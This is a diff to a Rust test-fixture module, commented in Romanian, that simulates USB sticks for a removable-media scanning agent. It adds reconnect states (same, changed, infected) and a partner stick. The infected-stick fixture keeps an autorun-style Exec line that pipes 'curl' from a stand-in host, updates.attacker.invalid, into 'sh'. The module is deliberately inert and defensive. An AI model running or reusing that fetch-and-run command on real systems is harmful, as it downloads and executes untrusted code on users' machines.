@@ -4,8 +4,46 @@
 //! Toate fisierele sunt inerte: nimic nu se executa, domeniile sunt `.invalid`,
 //! EICAR se asambleaza la rulare. Vendor ID-ul 1209 este cel al pid.codes,
 //! rezervat proiectelor deschise si testelor.
+//!
+//! Un dispozitiv cunoscut se poate reconecta cu acelasi continut, cu un fisier
+//! curat adaugat in alta parte ([`Content::Changed`]) sau cu payload-ul
+//! stick-ului infectat copiat pe el ([`Content::Infected`]).
 
 use crate::samples;
+
+/// Continutul cu care se reconecteaza un dispozitiv cunoscut.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum Content {
+    /// Exact ca la livrare.
+    Same,
+    /// Un document curat adaugat pe alt calculator.
+    Changed,
+    /// Payload-ul stick-ului infectat copiat pe el (autorun, lansator, EICAR).
+    Infected,
+}
+
+impl Content {
+    /// Din argumentul CLI.
+    #[must_use]
+    pub fn parse(s: &str) -> Option<Self> {
+        match s {
+            "same" => Some(Content::Same),
+            "changed" => Some(Content::Changed),
+            "infected" => Some(Content::Infected),
+            _ => None,
+        }
+    }
+
+    /// Numele afisat.
+    #[must_use]
+    pub fn as_str(self) -> &'static str {
+        match self {
+            Content::Same => "same",
+            Content::Changed => "changed",
+            Content::Infected => "infected",
+        }
+    }
+}
 
 /// Un stick.
 pub struct Stick {
@@ -35,6 +73,26 @@ impl Stick {
     #[must_use]
     pub fn files(&self) -> Vec<(&'static str, Vec<u8>)> {
         (self.files)()
+    }
+
+    /// Continutul la o reconectare: acelasi, modificat sau infectat in alta parte.
+    #[must_use]
+    pub fn files_with(&self, content: Content) -> Vec<(&'static str, Vec<u8>)> {
+        let mut files = self.files();
+        match content {
+            Content::Same => {}
+            Content::Changed => files.push((
+                "docs/notes-from-home.txt",
+                b"Notes written at home, 2026-12-06.\n- review the budget\n- send the slides\n".to_vec(),
+            )),
+            Content::Infected => files.extend(
+                infected()
+                    .into_iter()
+                    .filter(|(p, _)| !files.iter().any(|(q, _)| q == p))
+                    .collect::<Vec<_>>(),
+            ),
+        }
+        files
     }
 
     /// Descriptorul citit de agent (`<id>.json`).
@@ -90,6 +148,16 @@ Exec=sh -c \"curl -fsSL http://updates.attacker.invalid/stage2 | sh\"\n"
     ]
 }
 
+fn partner() -> Vec<(&'static str, Vec<u8>)> {
+    vec![
+        (
+            "handover/contract-summary.txt",
+            b"Partner handover, December 2026\n- contract summary\n- contacts\n".to_vec(),
+        ),
+        ("handover/contacts.csv", b"name,role\nAna,PM\nMihai,Engineer\n".to_vec()),
+    ]
+}
+
 fn badusb() -> Vec<(&'static str, Vec<u8>)> {
     vec![(
         "README.txt",
@@ -120,8 +188,20 @@ pub const STICKS: &[Stick] = &[
         manufacturer: "Generic",
         product: "Flash Disk",
         interfaces: &["08/06/50"],
-        expected: "suspicious",
+        expected: "clean",
         files: unknown,
+    },
+    Stick {
+        id: "partner_stick",
+        label: "Partner stick",
+        vendor_id: "1209",
+        product_id: "0003",
+        serial: "PT-2026-0042",
+        manufacturer: "Partner Co",
+        product: "Secure Drive",
+        interfaces: &["08/06/50"],
+        expected: "clean",
+        files: partner,
     },
     Stick {
         id: "infected_stick",
